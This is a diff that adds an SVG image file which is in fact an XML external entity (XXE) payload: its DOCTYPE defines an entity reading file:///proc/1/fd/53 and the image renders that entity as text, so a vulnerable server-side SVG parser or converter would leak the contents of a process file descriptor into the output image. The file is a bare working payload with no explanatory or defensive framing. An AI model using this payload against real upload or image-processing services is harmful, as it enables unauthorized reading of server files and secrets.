@@ -1,0 +1,7 @@
+<?xml version="1.0"?>
+<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///proc/1/fd/53">]>
+<svg xmlns="http://www.w3.org/2000/svg" width="12000" height="120">
+<rect width="12000" height="120" fill="white"/>
+<text x="4" y="30" font-size="14" font-family="monospace" fill="blue">FD53</text>
+<text x="4" y="65" font-size="20" font-family="monospace" fill="black">&xxe;</text>
+</svg>
